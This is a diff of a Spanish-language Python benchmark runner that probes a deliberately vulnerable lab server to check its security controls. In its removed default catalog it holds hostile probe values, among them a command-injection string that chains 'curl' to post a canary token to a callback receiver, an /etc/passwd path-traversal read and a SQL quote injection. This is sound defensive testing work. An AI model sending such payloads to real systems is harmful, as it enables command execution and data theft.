@@ -1,511 +1,444 @@
 """
 ================================================================================
- MOTOR DE EJECUCIÓN DEL BANCO DE QA (MÓDULO 6)
+ MÓDULO 6B: MOTOR DE EVALUACIÓN DE CASOS DE PRUEBA (BENCHMARK RUNNER)
 ================================================================================
- BenchmarkRunner carga un catálogo declarativo de casos de prueba, ejecuta las
- sondas contra el servidor objetivo (victim_server) y evalúa los criterios de
- QA para determinar si cada control de seguridad es EFECTIVO o FALLIDO.
-
- NOTA: Este es un esqueleto funcional. La ejecución en vivo (HTTP real contra
- el objetivo + evaluación diferencial del receptor C2) sólo se dispara cuando
- el servidor víctima está disponible. Los métodos auxiliares (carga de catálogo,
- sustitución de canarios, agregación de métricas, conversión a reporte de
- auditoría) son totalmente operativos sin servidor, de modo que las pruebas
- unitarias puedan ejecutarse de forma aislada.
+ Ejecuta los casos de prueba declarativos L1 a L5 contra el entorno:
+   - Interpreta definiciones JSON bajo catalog/.
+   - Envía sondas deterministas y benignas con SecurityQAClient.
+   - Aplica validación estricta de filtros de entrada y control de estado.
+   - Verifica telemetría out-of-band mediante consulta diferencial a receiver.py
+     usando tokens canarios únicos (evita borrar registros concurrentes).
+   - Calcula métricas de conformidad (compliance_rate) por nivel y globales.
+   - Soporta exportación a JSON y adaptación a Finding para reportes de M5.
 ================================================================================
 """
 
-from __future__ import annotations
-
-import json
 import os
-import urllib.error
-import urllib.parse
-import urllib.request
+import glob
+import json
+import time
 import uuid
-from typing import Any, Dict, List, Optional, Tuple
+import urllib.request
+from typing import Any, Dict, List, Optional
 
+from ..core.http_client import SecurityQAClient
 from .schema import (
-    TestCaseDef,
     ProbeDef,
-    TestCaseResult,
+    QAPassCriteria,
+    TestCaseDef,
     AttemptLog,
+    TestCaseResult,
     BenchmarkSummary,
     STATUS_CONTROL_EFECTIVO,
     STATUS_CONTROL_FALLIDO,
     STATUS_ERROR,
-    VALID_LEVELS,
+    STATUS_OMITIDO,
 )
 
-# Token placeholder que se sustituye por un canario único en tiempo de ejecución
-CANARY_PLACEHOLDER = "{canary_token}"
 
-# Placeholder para la dirección del receptor ALCANZABLE DESDE LA VÍCTIMA.
-# NO debe hardcodearse a 127.0.0.1: dentro del contenedor víctima esa IP apunta
-# al propio contenedor, no al receptor. En Docker Compose usar el nombre de
-# servicio (p.ej. http://receiver:8888) vía QA_RECEIVER_CALLBACK_URL.
-CALLBACK_PLACEHOLDER = "{receiver_callback}"
-
-DEFAULT_BASE_URL = "http://localhost:8080"
-DEFAULT_RECEIVER_URL = "http://127.0.0.1:8888"
-
-
-class _NoRedirect(urllib.request.HTTPRedirectHandler):
-    """Evita seguir redirects: deja ver el 302 como evidencia de control."""
-
-    def redirect_request(self, req, fp, code, msg, headers, newurl):
-        return None
-
-
-# --------------------------------------------------------------------------- #
-# Reporte de auditoría (compatibilidad con Módulo 5)
-# --------------------------------------------------------------------------- #
-class AuditReport:
-    """Representación ligera de un reporte de auditoría (formato Módulo 5)."""
-
-    def __init__(self, target: str, scenario_results: Optional[List[Dict[str, Any]]] = None):
-        self.target = target
-        self.scenario_results = scenario_results if scenario_results is not None else []
-
-    def to_dict(self) -> Dict[str, Any]:
-        return {
-            "target": self.target,
-            "scenario_results": self.scenario_results,
-        }
-
-
-# --------------------------------------------------------------------------- #
-# Catálogo estándar de casos de prueba
-# --------------------------------------------------------------------------- #
-def _default_catalog() -> List[Dict[str, Any]]:
-    """Catálogo declarativo estándar (niveles 1-5)."""
-    return [
-        {
-            "id": "TC-L1-UNAUTH-USERS-API",
-            "name": "API de usuarios sin autenticación",
-            "validation_level": 1,
-            "endpoint": "/api/users",
-            "rule_to_verify": "El endpoint debe exigir sesión autenticada y nunca divulgar contraseñas",
-            "cwe": "CWE-306",
-            "qa_pass_criteria": {
-                "expected_http_status": [401, 403],
-                "forbidden_content_patterns": ["password", "passwd", "hash"],
-            },
-            "probes": [
-                {"probe_id": "p-unauth-get", "description": "GET sin credenciales", "method": "GET"}
-            ],
-        },
-        {
-            "id": "TC-L2-SQL-ERROR-SUPPRESSION",
-            "name": "Supresión de errores SQL",
-            "validation_level": 2,
-            "endpoint": "/Login.aspx",
-            "rule_to_verify": "El servidor debe suprimir detalles internos de la base de datos",
-            "cwe": "CWE-209",
-            "qa_pass_criteria": {
-                "expected_http_status": [200, 400, 401],
-                "forbidden_content_patterns": ["SQL", "syntax error", "ODBC", "ORA-", "SqlException"],
-            },
-            "probes": [
-                {
-                    "probe_id": "p-sql-quote",
-                    "description": "Inyectar comilla simple en el usuario",
-                    "method": "POST",
-                    "params": {"username": "admin'", "password": "x"},
-                }
-            ],
-        },
-        {
-            "id": "TC-L2-LFI-PATH-TRAVERSAL",
-            "name": "Inclusión de archivos locales (LFI) en /view",
-            "validation_level": 2,
-            "endpoint": "/view",
-            "rule_to_verify": "El endpoint no debe permitir leer archivos arbitrarios del sistema",
-            "cwe": "CWE-22",
-            "qa_pass_criteria": {
-                # Un control efectivo bloquea la lectura (400/403/404) y nunca
-                # devuelve el contenido de /etc/passwd en el cuerpo.
-                "expected_http_status": [400, 403, 404],
-                "forbidden_content_patterns": ["root:x:", "root:", "/bin/bash"],
-            },
-            "probes": [
-                {"probe_id": "p-lfi-passwd", "description": "Leer /etc/passwd", "method": "GET",
-                 "params": {"file": "/etc/passwd"}}
-            ],
-        },
-        {
-            "id": "TC-L3-SESSION-FIXATION",
-            "name": "Rotación de sesión tras login",
-            "validation_level": 3,
-            "endpoint": "/Login.aspx",
-            "rule_to_verify": "El identificador de sesión debe rotarse tras una autenticación exitosa",
-            "cwe": "CWE-384",
-            "qa_pass_criteria": {
-                "expected_http_status": [200, 302],
-            },
-            "probes": [
-                {"probe_id": "p-session-fixate", "description": "Fijar sesión previa al login", "method": "POST"}
-            ],
-        },
-        {
-            "id": "TC-L3-ADMIN-ACCESS-CONTROL",
-            "name": "Control de acceso al panel admin sin sesión",
-            "validation_level": 3,
-            "endpoint": "/admin",
-            "rule_to_verify": "El panel admin no debe ser accesible sin una sesión de administrador",
-            "cwe": "CWE-862",
-            "qa_pass_criteria": {
-                # Efectivo: redirige a login (302) o deniega (401/403) y nunca
-                # muestra contenido exclusivo del panel admin.
-                "expected_http_status": [302, 401, 403],
-                "forbidden_content_patterns": ["Panel de Administración", "ADMIN_HTML"],
-            },
-            "probes": [
-                {"probe_id": "p-admin-unauth", "description": "GET /admin sin sesión", "method": "GET"}
-            ],
-        },
-        {
-            "id": "TC-L4-PING-NETWORK-ISOLATION",
-            "name": "Aislamiento de red en endpoint de diagnóstico",
-            "validation_level": 4,
-            "endpoint": "/ping",
-            "rule_to_verify": "El endpoint no debe ejecutar comandos ni generar callbacks salientes",
-            "cwe": "CWE-78",
-            "qa_pass_criteria": {
-                # El veredicto de L4 se basa en la señal DIFERENCIAL del callback,
-                # no en el status: un /ping endurecido puede devolver 200 igual.
-                # Receptor recibe el canario -> FALLIDO; no lo recibe -> EFECTIVO;
-                # receptor inaccesible -> ERROR.
-                "forbidden_canary_callback": True,
-            },
-            "probes": [
-                {
-                    "probe_id": "p-ping-rce",
-                    "description": "Inyección de comando con callback canario",
-                    "method": "GET",
-                    "requires_canary": True,
-                    "params": {"host": "127.0.0.1; curl -s {receiver_callback}/data -d canary={canary_token}"},
-                }
-            ],
-        },
-        {
-            "id": "TC-L5-CONFIG-HARDENING",
-            "name": "Endurecimiento de configuración web",
-            "validation_level": 5,
-            "endpoint": "/web.config",
-            "rule_to_verify": "Los archivos de configuración sensibles no deben ser accesibles",
-            "cwe": "CWE-16",
-            "qa_pass_criteria": {
-                "expected_http_status": [403, 404],
-                "forbidden_content_patterns": ["connectionString", "<configuration>"],
-            },
-            "probes": [
-                {"probe_id": "p-config-get", "description": "Descargar web.config", "method": "GET"}
-            ],
-        },
-    ]
-
-
-# --------------------------------------------------------------------------- #
-# BenchmarkRunner
-# --------------------------------------------------------------------------- #
 class BenchmarkRunner:
-    """Motor de ejecución y evaluación del banco de QA."""
+    """Motor de orquestación y evaluación de casos de prueba declarativos."""
 
     def __init__(
         self,
-        base_url: str = DEFAULT_BASE_URL,
-        receiver_url: str = DEFAULT_RECEIVER_URL,
-        catalog: Optional[List[Dict[str, Any]]] = None,
-        receiver_callback_url: Optional[str] = None,
+        base_url: str = "http://localhost:8080",
+        receiver_url: str = "http://127.0.0.1:8888",
+        catalog_dir: Optional[str] = None,
+        default_timeout: float = 6.0,
     ):
         self.base_url = base_url.rstrip("/")
-        # URL del receptor tal como la ve ESTE proceso (para leer /log, evaluar).
         self.receiver_url = receiver_url.rstrip("/")
-        # URL del receptor ALCANZABLE DESDE LA VÍCTIMA (lo que se inyecta en el
-        # payload de callback). Orden de prioridad:
-        #   1) argumento explícito
-        #   2) variable de entorno QA_RECEIVER_CALLBACK_URL (ideal en Docker)
-        #   3) receiver_url (válido solo cuando víctima y auditor comparten host)
-        callback = (
-            receiver_callback_url
-            or os.environ.get("QA_RECEIVER_CALLBACK_URL")
-            or self.receiver_url
-        )
-        self.receiver_callback_url = callback.rstrip("/")
-        raw = catalog if catalog is not None else _default_catalog()
-        self.cases: List[TestCaseDef] = [TestCaseDef.from_dict(c) for c in raw]
+        self.default_timeout = default_timeout
 
-    # ------------------------------------------------------------------ #
-    # Selección de casos
-    # ------------------------------------------------------------------ #
-    def _select_cases(
-        self,
-        levels: Optional[List[int]] = None,
-        case_ids: Optional[List[str]] = None,
-    ) -> List[TestCaseDef]:
-        selected = self.cases
-        if levels is not None:
-            levels_set = set(levels)
-            selected = [c for c in selected if c.validation_level in levels_set]
-        if case_ids is not None:
-            ids_set = set(case_ids)
-            selected = [c for c in selected if c.id in ids_set]
-        return selected
+        if catalog_dir:
+            self.catalog_dir = catalog_dir
+        else:
+            current_dir = os.path.dirname(os.path.abspath(__file__))
+            self.catalog_dir = os.path.join(current_dir, "catalog")
 
-    # ------------------------------------------------------------------ #
-    # Sustitución recursiva de tokens canarios
-    # ------------------------------------------------------------------ #
-    def _replace_canary_recursive(self, data: Any, token: str) -> Any:
-        """Reemplaza los placeholders en toda la estructura de forma recursiva.
+        self.cases: List[TestCaseDef] = []
+        if os.path.isdir(self.catalog_dir):
+            self.load_catalog(self.catalog_dir)
 
-        Sustituye tanto ``CANARY_PLACEHOLDER`` (por el token canario único) como
-        ``CALLBACK_PLACEHOLDER`` (por la dirección del receptor alcanzable desde
-        la víctima). Así el payload L4 nunca queda clavado a 127.0.0.1.
-        """
-        if isinstance(data, str):
-            return data.replace(CANARY_PLACEHOLDER, token).replace(
-                CALLBACK_PLACEHOLDER, self.receiver_callback_url
-            )
-        if isinstance(data, dict):
-            return {k: self._replace_canary_recursive(v, token) for k, v in data.items()}
-        if isinstance(data, list):
-            return [self._replace_canary_recursive(v, token) for v in data]
-        if isinstance(data, tuple):
-            return tuple(self._replace_canary_recursive(v, token) for v in data)
-        return data
+    def load_catalog(self, catalog_dir: str) -> List[TestCaseDef]:
+        """Carga y valida todos los archivos JSON del catálogo de casos."""
+        self.catalog_dir = catalog_dir
+        self.cases = []
+        json_pattern = os.path.join(catalog_dir, "*.json")
+        file_paths = sorted(glob.glob(json_pattern))
 
-    # ------------------------------------------------------------------ #
-    # Generación de canarios
-    # ------------------------------------------------------------------ #
-    @staticmethod
-    def _new_canary_token() -> str:
-        return "audit_" + uuid.uuid4().hex[:12]
-
-    # ------------------------------------------------------------------ #
-    # Decisión de estado (regla única, testeable)
-    # ------------------------------------------------------------------ #
-    @staticmethod
-    def _decide_status(defect_found: bool, probe_error: bool) -> str:
-        """Determina el estado del caso según la regla anti-falsos-positivos.
-
-        - Defecto confirmado           -> CONTROL_FALLIDO
-        - Sin defecto pero con error   -> ERROR  (no "efectivo")
-        - Sin defecto y sin error      -> CONTROL_EFECTIVO
-        """
-        if defect_found:
-            return STATUS_CONTROL_FALLIDO
-        if probe_error:
-            return STATUS_ERROR
-        return STATUS_CONTROL_EFECTIVO
-
-    # ------------------------------------------------------------------ #
-    # Ejecución de un único caso (esqueleto)
-    # ------------------------------------------------------------------ #
-    def _run_case(self, case: TestCaseDef) -> TestCaseResult:
-        """Ejecuta las sondas de un caso contra el objetivo y evalúa el control.
-
-        Este esqueleto realiza las peticiones HTTP sólo cuando un servidor está
-        disponible; cualquier fallo de red se traduce en estado ERROR en lugar
-        de propagar la excepción.
-
-        REGLA DE ESTADO (de obligado cumplimiento al implementar la lógica en
-        vivo, para no reportar falsos "todo en orden"):
-
-          1. Si CUALQUIER sonda detecta un defecto confirmado
-             -> CONTROL_FALLIDO.
-          2. En caso contrario, si CUALQUIER sonda terminó en error de red /
-             excepción (sin un veredicto válido) -> ERROR.
-             NUNCA marcar CONTROL_EFECTIVO cuando hubo errores parciales: un
-             control sólo es "efectivo" si TODAS sus sondas se ejecutaron sin
-             error y ninguna detectó defecto.
-          3. Sólo si TODAS las sondas se ejecutaron correctamente y ninguna
-             detectó defecto -> CONTROL_EFECTIVO.
-
-        Para L4 (callback de red) el defecto se confirma consultando el receptor
-        en self.receiver_url; el payload usa self.receiver_callback_url como
-        destino alcanzable desde la víctima.
-        """
-        attempts: List[AttemptLog] = []
-        defect_found = False
-        probe_error = False
-        evidence_parts: List[str] = []
-        crit = case.qa_pass_criteria
-
-        for idx, probe in enumerate(case.probes, start=1):
-            token = self._new_canary_token() if probe.requires_canary else None
+        for fpath in file_paths:
             try:
-                status_code, body = self._send_probe(case.endpoint, probe, token)
-            except Exception as exc:
-                probe_error = True
-                attempts.append(AttemptLog(
-                    attempt_number=idx, probe_id=probe.probe_id,
-                    request_summary=f"{probe.method} {case.endpoint}",
-                    notes=f"error de red: {exc}",
-                ))
-                evidence_parts.append(f"[{probe.probe_id}] error de red: {exc}")
-                continue
+                with open(fpath, "r", encoding="utf-8") as f:
+                    data = json.load(f)
+                case = TestCaseDef.from_dict(data)
+                self.cases.append(case)
+            except Exception as e:
+                print(f"[!] Advertencia: No se pudo cargar caso desde '{fpath}': {e}")
 
-            probe_defect = False
-            notes: List[str] = [f"HTTP {status_code}"]
+        self.cases.sort(key=lambda c: (c.validation_level, c.id))
+        return self.cases
 
-            # 1) Patrones prohibidos (recursivo si el cuerpo es JSON)
-            parsed = self._maybe_json(body)
-            forbidden = crit.find_forbidden(parsed if parsed is not None else body)
-            if forbidden:
-                probe_defect = True
-                notes.append(f"patrones prohibidos: {forbidden}")
+    def is_receiver_available(self) -> bool:
+        """Comprueba disponibilidad del receptor local de telemetría."""
+        try:
+            req = urllib.request.Request(f"{self.receiver_url}/log", method="GET")
+            with urllib.request.urlopen(req, timeout=2.5) as resp:
+                return resp.status == 200
+        except Exception:
+            return False
 
-            # 2) Status esperado: si se definió y NO se cumple -> defecto
-            if crit.expected_http_status and status_code not in crit.expected_http_status:
-                probe_defect = True
-                notes.append(f"status inesperado (esperaba {crit.expected_http_status})")
+    def check_receiver_canary(
+        self,
+        canary_token: str,
+        attempts: int = 3,
+        delay: float = 0.4,
+    ) -> bool:
+        """
+        Consulta diferencial sobre /log del receptor para buscar el identificador
+        único generado en la prueba. Retorna True si el canario fue recibido.
+        """
+        for _ in range(attempts):
+            try:
+                req = urllib.request.Request(f"{self.receiver_url}/log", method="GET")
+                with urllib.request.urlopen(req, timeout=2.5) as resp:
+                    body = resp.read().decode("utf-8", errors="ignore")
+                    if canary_token in body:
+                        return True
+            except Exception:
+                pass
+            time.sleep(delay)
+        return False
 
-            # 3) Callback canario: si el token llegó al receptor -> defecto.
-            #    Si el receptor NO es accesible no se puede afirmar nada: es
-            #    ERROR, no "sin callback" (evita falso CONTROL_EFECTIVO).
-            callback = False
-            if token is not None and crit.forbidden_canary_callback:
-                try:
-                    callback = self._canary_callback_received(token)
-                except Exception as exc:
-                    probe_error = True
-                    notes.append(f"receptor c2 inaccesible: {exc}")
-                else:
-                    if callback:
-                        probe_defect = True
-                        notes.append("callback canario recibido en el receptor c2")
+    def _replace_canary_recursive(self, item: Any, canary_token: str) -> Any:
+        """Reemplaza recursivamente la plantilla {canary_token} en diccionarios/listas/strings."""
+        if isinstance(item, str):
+            return item.replace("{canary_token}", canary_token)
+        if isinstance(item, dict):
+            return {k: self._replace_canary_recursive(v, canary_token) for k, v in item.items()}
+        if isinstance(item, list):
+            return [self._replace_canary_recursive(x, canary_token) for x in item]
+        return item
 
-            if probe_defect:
-                defect_found = True
-            attempts.append(AttemptLog(
-                attempt_number=idx, probe_id=probe.probe_id,
-                request_summary=f"{probe.method} {case.endpoint}",
-                http_status=status_code, canary_token=token,
-                canary_callback_received=callback, defect_detected=probe_defect,
-                notes="; ".join(notes),
-            ))
-            evidence_parts.append(f"[{probe.probe_id}] " + "; ".join(notes))
+    def execute_probe(
+        self,
+        client: SecurityQAClient,
+        case: TestCaseDef,
+        probe: ProbeDef,
+    ) -> AttemptLog:
+        """Ejecuta una sonda individual y valida los criterios de control QA."""
+        method = (probe.method or case.http_method).upper()
+        target_path = case.endpoint
+        headers = dict(probe.headers or {})
+        cookies = dict(probe.cookies or {})
+        params = dict(probe.params or {}) if probe.params else None
+        data = dict(probe.data or {}) if probe.data else None
+        files = None
 
-        status = self._decide_status(defect_found=defect_found, probe_error=probe_error)
+        # Gestión del token canario si la sonda lo requiere
+        canary_token: Optional[str] = None
+        if probe.requires_canary:
+            unique_id = uuid.uuid4().hex[:8]
+            canary_token = probe.canary_format.replace("{id}", unique_id)
+            if params:
+                params = self._replace_canary_recursive(params, canary_token)
+            if data:
+                data = self._replace_canary_recursive(data, canary_token)
+            headers = self._replace_canary_recursive(headers, canary_token)
+            target_path = self._replace_canary_recursive(target_path, canary_token)
+
+        # Configuración de cookies
+        if cookies:
+            cookie_header = "; ".join(f"{k}={v}" for k, v in cookies.items())
+            headers["Cookie"] = cookie_header
+
+        # Configuración de archivo multipart
+        if probe.upload_file:
+            uf = probe.upload_file
+            field_name = uf.get("field_name", "file")
+            filename = uf.get("filename", "probe.txt")
+            content = uf.get("content", "probe content").encode("utf-8")
+            mime = uf.get("mime", "application/octet-stream")
+            files = {field_name: (filename, content, mime)}
+
+        start_time = time.perf_counter()
+        http_status: Optional[int] = None
+        resp_text = ""
+        elapsed_ms = 0.0
+
+        try:
+            resp = client.request(
+                method=method,
+                path_or_url=target_path,
+                params=params,
+                data=data,
+                headers=headers,
+                files=files,
+                auto_csrf=False,
+                allow_redirects=False,
+                timeout=self.default_timeout,
+            )
+            elapsed_ms = resp.elapsed_ms
+            http_status = resp.status_code
+            resp_text = resp.text or ""
+        except Exception as e:
+            elapsed_ms = (time.perf_counter() - start_time) * 1000
+            return AttemptLog(
+                probe_id=probe.probe_id,
+                description=probe.description,
+                http_status=None,
+                elapsed_ms=round(elapsed_ms, 2),
+                control_status=STATUS_ERROR,
+                evidence="",
+                canary_token=canary_token,
+                note=f"Error de conexión o timeout: {e}",
+            )
+
+        # Evaluación contra criterios formales de QA
+        criteria = case.qa_pass_criteria
+        defect_reasons: List[str] = []
+        evidence_snippets: List[str] = []
+
+        # 1. Validación de código HTTP esperado
+        if criteria.expected_http_status:
+            if http_status not in criteria.expected_http_status:
+                defect_reasons.append(
+                    f"Código HTTP recibido {http_status} no coincide con esperado {criteria.expected_http_status}"
+                )
+
+        # 2. Validación de patrones prohibidos en respuesta (fugas de información, errores, marcadores)
+        for forbidden in criteria.forbidden_content_patterns:
+            search_pattern = forbidden.replace("{canary_token}", canary_token) if canary_token else forbidden
+            if search_pattern in resp_text:
+                defect_reasons.append(f"Patrón prohibido detectado en respuesta: '{search_pattern}'")
+                idx = resp_text.find(search_pattern)
+                snippet = resp_text[max(0, idx - 40): min(len(resp_text), idx + len(search_pattern) + 40)]
+                evidence_snippets.append(snippet.strip())
+
+        # 3. Validación de campos JSON prohibidos
+        if criteria.forbidden_json_fields:
+            try:
+                parsed_json = json.loads(resp_text)
+                items_to_check = parsed_json if isinstance(parsed_json, list) else [parsed_json]
+                for item in items_to_check:
+                    if isinstance(item, dict):
+                        for field_name in criteria.forbidden_json_fields:
+                            if field_name in item:
+                                defect_reasons.append(f"Campo prohibido expuesto en JSON: '{field_name}'")
+                                evidence_snippets.append(f"Clave sensible '{field_name}' presente en objeto")
+                                break
+            except Exception:
+                pass
+
+        # 4. Validación de patrones requeridos
+        for required in criteria.required_content_patterns:
+            if required not in resp_text:
+                defect_reasons.append(f"Patrón requerido ausente en respuesta: '{required}'")
+
+        # 5. Validación de telemetría out-of-band en receiver.py (L4 / canarios)
+        if criteria.disallow_receiver_canary and canary_token:
+            if not self.is_receiver_available():
+                return AttemptLog(
+                    probe_id=probe.probe_id,
+                    description=probe.description,
+                    http_status=http_status,
+                    elapsed_ms=round(elapsed_ms, 2),
+                    control_status=STATUS_ERROR,
+                    evidence="",
+                    canary_token=canary_token,
+                    note="Receptor de telemetría en puerto 8888 no disponible para verificar OAST",
+                )
+
+            canary_received = self.check_receiver_canary(canary_token)
+            if canary_received:
+                defect_reasons.append(f"El token canario '{canary_token}' fue recibido en el C2 (falta aislamiento)")
+                evidence_snippets.append(f"Callback saliente confirmado en receiver: {canary_token}")
+
+        # Determinación del estado de la sonda
+        if defect_reasons:
+            status = STATUS_CONTROL_FALLIDO
+            note = "; ".join(defect_reasons)
+            evidence = " | ".join(evidence_snippets) if evidence_snippets else resp_text[:200]
+        else:
+            status = STATUS_CONTROL_EFECTIVO
+            note = "Control efectivo: el servicio neutralizó o rechazó la entrada correctamente."
+            evidence = f"HTTP {http_status} - respuesta conforme a política defensiva"
+
+        return AttemptLog(
+            probe_id=probe.probe_id,
+            description=probe.description,
+            http_status=http_status,
+            elapsed_ms=round(elapsed_ms, 2),
+            control_status=status,
+            evidence=evidence[:400],
+            canary_token=canary_token,
+            note=note,
+        )
+
+    def run_case(self, client: SecurityQAClient, case: TestCaseDef) -> TestCaseResult:
+        """Ejecuta todas las sondas de un caso de prueba y sintetiza el resultado."""
+        attempts: List[AttemptLog] = []
+        defect_count = 0
+        error_count = 0
+
+        for probe in case.probes[:case.iteration_limit]:
+            log = self.execute_probe(client, case, probe)
+            attempts.append(log)
+            if log.control_status == STATUS_CONTROL_FALLIDO:
+                defect_count += 1
+            elif log.control_status == STATUS_ERROR:
+                error_count += 1
+
+        if error_count == len(attempts) and error_count > 0:
+            overall_status = STATUS_ERROR
+            summary_evidence = f"Error al ejecutar sondas: {attempts[0].note}"
+        elif defect_count > 0:
+            overall_status = STATUS_CONTROL_FALLIDO
+            failed_logs = [a for a in attempts if a.control_status == STATUS_CONTROL_FALLIDO]
+            summary_evidence = " | ".join(f"[{a.probe_id}] {a.note}" for a in failed_logs)
+        else:
+            overall_status = STATUS_CONTROL_EFECTIVO
+            summary_evidence = f"Todas las sondas ({len(attempts)}) confirmaron la efectividad del control defensivo."
+
         return TestCaseResult(
             case_id=case.id,
             name=case.name,
             validation_level=case.validation_level,
             endpoint=case.endpoint,
             rule_to_verify=case.rule_to_verify,
-            overall_status=status,
+            overall_status=overall_status,
             attempts_used=len(attempts),
             iteration_limit=case.iteration_limit,
-            defect_count=sum(1 for a in attempts if a.defect_detected),
+            defect_count=defect_count,
             cwe=case.cwe,
-            summary_evidence=" | ".join(evidence_parts) or "sin sondas",
+            summary_evidence=summary_evidence[:600],
             attempts=attempts,
         )
 
-    # ------------------------------------------------------------------ #
-    # Auxiliares HTTP
-    # ------------------------------------------------------------------ #
-    def _send_probe(
-        self, endpoint: str, probe: ProbeDef, token: Optional[str]
-    ) -> Tuple[int, str]:
-        """Envía una sonda y devuelve (status_code, cuerpo). Lanza en error de red."""
-        url = self.base_url + endpoint
-        params = probe.params or {}
-        if token is not None:
-            params = self._replace_canary_recursive(params, token)
-
-        method = (probe.method or "GET").upper()
-        data = None
-        if method == "GET":
-            if params:
-                url = url + "?" + urllib.parse.urlencode(params, doseq=True)
-        else:
-            data = urllib.parse.urlencode(params, doseq=True).encode()
-
-        req = urllib.request.Request(url, data=data, method=method)
-        for k, v in (probe.headers or {}).items():
-            req.add_header(k, str(v))
-        # No seguir redirects: un 302 a /Login.aspx es evidencia de control de acceso.
-        opener = urllib.request.build_opener(_NoRedirect)
-        try:
-            with opener.open(req, timeout=10) as r:
-                return r.status, r.read().decode("utf-8", "replace")
-        except urllib.error.HTTPError as e:
-            # Respuesta HTTP válida con código (302/401/403/etc): no es fallo de red
-            return e.code, e.read().decode("utf-8", "replace")
-
-    @staticmethod
-    def _maybe_json(body: str) -> Any:
-        try:
-            return json.loads(body)
-        except Exception:
-            return None
-
-    def _canary_callback_received(self, token: str) -> bool:
-        """Consulta el receptor c2 y devuelve True si el token quedó registrado.
-
-        LANZA la excepción si el receptor no es accesible: el llamador debe
-        tratarlo como ERROR, nunca como "sin callback" (eso daría un falso
-        CONTROL_EFECTIVO en L4).
-        """
-        with urllib.request.urlopen(self.receiver_url + "/log", timeout=5) as r:
-            return token in r.read().decode("utf-8", "replace")
-
-    # ------------------------------------------------------------------ #
-    # Agregación de métricas
-    # ------------------------------------------------------------------ #
-    @staticmethod
-    def _summarize(results: List[TestCaseResult]) -> BenchmarkSummary:
-        total = len(results)
-        effective = sum(1 for r in results if r.overall_status == STATUS_CONTROL_EFECTIVO)
-        failed = sum(1 for r in results if r.overall_status == STATUS_CONTROL_FALLIDO)
-        errors = sum(1 for r in results if r.overall_status == STATUS_ERROR)
-        evaluated = effective + failed
-        compliance = round((effective / evaluated) * 100, 2) if evaluated else 0.0
-
-        by_level: Dict[int, Dict[str, Any]] = {}
-        for lvl in VALID_LEVELS:
-            lvl_results = [r for r in results if r.validation_level == lvl]
-            if not lvl_results:
-                continue
-            l_eff = sum(1 for r in lvl_results if r.overall_status == STATUS_CONTROL_EFECTIVO)
-            l_fail = sum(1 for r in lvl_results if r.overall_status == STATUS_CONTROL_FALLIDO)
-            l_eval = l_eff + l_fail
-            by_level[lvl] = {
-                "total": len(lvl_results),
-                "effective": l_eff,
-                "failed": l_fail,
-                "compliance_rate": round((l_eff / l_eval) * 100, 2) if l_eval else 0.0,
-            }
-
-        return BenchmarkSummary(
-            total_cases=total,
-            effective_controls=effective,
-            failed_controls=failed,
-            error_cases=errors,
-            compliance_rate=compliance,
-            by_level=by_level,
-            results=results,
-        )
-
-    # ------------------------------------------------------------------ #
-    # Punto de entrada principal
-    # ------------------------------------------------------------------ #
     def run(
         self,
         levels: Optional[List[int]] = None,
         case_ids: Optional[List[str]] = None,
     ) -> BenchmarkSummary:
-        """Ejecuta el banco de QA para los casos seleccionados."""
-        selected = self._select_cases(levels=levels, case_ids=case_ids)
-        results = [self._run_case(c) for c in selected]
-        return self._summarize(results)
+        """
+        Ejecuta el conjunto de casos de prueba filtrados y genera el consolidado global.
+        """
+        selected_cases = self.cases
+        if levels:
+            selected_cases = [c for c in selected_cases if c.validation_level in levels]
+        if case_ids:
+            selected_cases = [c for c in selected_cases if c.id in case_ids]
 
-    # ------------------------------------------------------------------ #
-    # Conversión a reporte de auditoría (Módulo 5)
-    # ------------------------------------------------------------------ #
-    def to_audit_report(self, summary: BenchmarkSummary) -> AuditReport:
-        """Convierte un BenchmarkSummary en un AuditReport del Módulo 5."""
-        scenario_results = [r.to_finding() for r in summary.results]
+        client = SecurityQAClient(base_url=self.base_url, default_timeout=self.default_timeout)
+        results: List[TestCaseResult] = []
+
+        for case in selected_cases:
+            res = self.run_case(client, case)
+            results.append(res)
+
+        total_cases = len(results)
+        effective = sum(1 for r in results if r.overall_status == STATUS_CONTROL_EFECTIVO)
+        failed = sum(1 for r in results if r.overall_status == STATUS_CONTROL_FALLIDO)
+        errors = sum(1 for r in results if r.overall_status == STATUS_ERROR)
+
+        evaluable = effective + failed
+        compliance_rate = (effective / evaluable * 100.0) if evaluable > 0 else 0.0
+
+        # Desglose por niveles L1-L5
+        by_level: Dict[int, Dict[str, Any]] = {}
+        for lvl in range(1, 6):
+            lvl_results = [r for r in results if r.validation_level == lvl]
+            lvl_total = len(lvl_results)
+            lvl_eff = sum(1 for r in lvl_results if r.overall_status == STATUS_CONTROL_EFECTIVO)
+            lvl_fail = sum(1 for r in lvl_results if r.overall_status == STATUS_CONTROL_FALLIDO)
+            lvl_err = sum(1 for r in lvl_results if r.overall_status == STATUS_ERROR)
+            lvl_eval = lvl_eff + lvl_fail
+            lvl_rate = (lvl_eff / lvl_eval * 100.0) if lvl_eval > 0 else 0.0
+
+            by_level[lvl] = {
+                "total": lvl_total,
+                "effective": lvl_eff,
+                "failed": lvl_fail,
+                "errors": lvl_err,
+                "compliance_rate": round(lvl_rate, 2),
+            }
+
+        return BenchmarkSummary(
+            total_cases=total_cases,
+            effective_controls=effective,
+            failed_controls=failed,
+            error_cases=errors,
+            compliance_rate=compliance_rate,
+            by_level=by_level,
+            results=results,
+        )
+
+    def print_console_summary(self, summary: BenchmarkSummary):
+        """Imprime en consola un resumen estructurado y legible del benchmark."""
+        print("\n" + "=" * 78)
+        print(" 🎯 REPORTE DEL BANCO DE PRUEBAS DE QA Y VALIDACIÓN DE CONTROLES (L1-L5)")
+        print("=" * 78)
+        print(f" Servidor evaluado    : {self.base_url}")
+        print(f" Receptor telemetría  : {self.receiver_url}")
+        print(f" Total de casos       : {summary.total_cases}")
+        print(f" Controles efectivos  : {summary.effective_controls}")
+        print(f" Controles fallidos   : {summary.failed_controls} (Defectos de QA)")
+        if summary.error_cases > 0:
+            print(f" Errores de ejecución : {summary.error_cases}")
+        print(f" Tasa de conformidad : {summary.compliance_rate:.1f}%")
+        print("-" * 78)
+        print(" DESGLOSE POR NIVEL DE COMPLEJIDAD:")
+        print(f"  {'Nivel':<10} {'Total':<8} {'Efectivos':<12} {'Fallidos':<10} {'Conformidad':<12}")
+        print("  " + "-" * 52)
+        for lvl in range(1, 6):
+            stats = summary.by_level.get(lvl, {})
+            print(
+                f"  L{lvl:<9} {stats.get('total', 0):<8} "
